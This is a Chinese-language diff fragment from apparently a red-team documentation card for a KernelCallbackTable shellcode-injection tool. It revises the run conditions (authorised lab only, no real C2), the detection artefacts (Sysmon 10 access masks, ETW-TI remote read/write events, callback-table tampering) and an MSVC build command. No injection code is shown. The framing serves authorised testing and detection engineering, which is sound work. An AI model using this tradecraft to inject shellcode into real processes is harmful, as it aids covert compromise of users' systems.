-条件：仅在已授权的隔离靶场、自有测试虚拟机或自建带窗口消息循环的 GUI 测试进程运行；`<TARGET_PID>` 与 `<SHELLCODE_FILE>` 必须由命令行、环境变量或 JSON 显式提供，桩仅用自备无害测试数据；五项构建号与布局偏移须先在目标版本用符号/调试器复核并经参数提供，不可核实则退出 3；注入端与目标须同为 AMD64、同会话同桌面且目标非 PPL；不编译产物、不提交二进制，也不连接任何真实 C2。
-检测/噪声：Sysmon 10（ProcessAccess，`GrantedAccess=0x438`，`CallTrace` 可见 `NtQueryInformationProcess`/`NtReadVirtualMemory`/`NtWriteVirtualMemory`）、ETW-TI 的 `READVM`/`WRITEVM`（`REMOTE` 关键字）与回调表篡改（表项指针脱离 `user32.dll` 模块范围）、目标侧 `SendMessageTimeoutW(WM_COPYDATA)` 跨进程窗口消息与 `KeUserModeCallback` 回调链、私有可执行页与 Sysmon 1 / 安全 4688；本程序 `stderr` 日志含 PID、PEB/回调表地址、远程基址与 `HWND`，属本机操作留痕；本卡不创建远程线程，通常不产生 Sysmon 8。
-构建：`cl /nologo /EHsc /std:c++17 /utf-8 /W3 /O2 KernelCallbackTable注入.cpp kernel32.lib user32.lib`（MSVC 19.3x，VS 2022 17.x x64 开发者命令提示符；Windows SDK 10.0.22621；输出 `KernelCallbackTable注入.exe`，编译产物不提交；运行前先 `--selftest` 做离线自检）。
+条件：见卡头前提；本段另需控制台或 `stderr` 可写以输出帮助与日志；正式运行须显式提供 `<TARGET_PID>`、`<SHELLCODE_FILE>` 与五项经复核的布局参数。
+检测/噪声：工具进程自身启动产生 Sysmon 1/4688，命令行含 `--pid`/`--shellcode`/布局参数；`--help`、配置错误与 `--selftest` 路径不打开目标进程、不产生跨进程内存访问；成功路径的清理留痕见第 8、9 段。
 
 ## 预期行为与失败分支
 
